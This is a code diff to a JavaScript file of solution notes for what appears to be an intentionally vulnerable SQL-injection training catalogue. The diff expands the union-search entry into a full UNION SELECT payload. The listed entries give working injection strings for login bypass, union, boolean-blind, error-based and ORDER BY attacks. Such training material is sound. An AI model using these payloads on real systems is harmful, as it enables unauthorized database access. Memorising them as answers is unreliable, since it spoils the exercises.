@@ -1,7 +1,8 @@
 // Human-readable solution notes for every catalogue entry.
 export const SOLUTIONS = {
   'sqli-login-bypass': 'POST /api/auth/login with username "\' OR 1=1--" and any password.',
-  'sqli-union-search': "GET /api/products?search=' UNION SELECT 1-- and look for the ZH-SQLI-UNION row.",
+  'sqli-union-search':
+    "GET /api/products?search=' UNION SELECT 999,'zh-sqli-union','ZH-SQLI-UNION','Leaked',1,1,'Injected row','flag'-- and look for the ZH-SQLI-UNION row.",
   'sqli-blind-boolean': 'Compare GET /api/lookup?id=1 AND 1=1 with id=1 AND 1=2.',
   'sqli-error-based': 'POST /api/lookup with {"id":"1\'"} and read the SQLite error.',
   'sqli-order-by': 'GET /api/products?sort=(CASE WHEN 1=1 THEN name ELSE price END).',
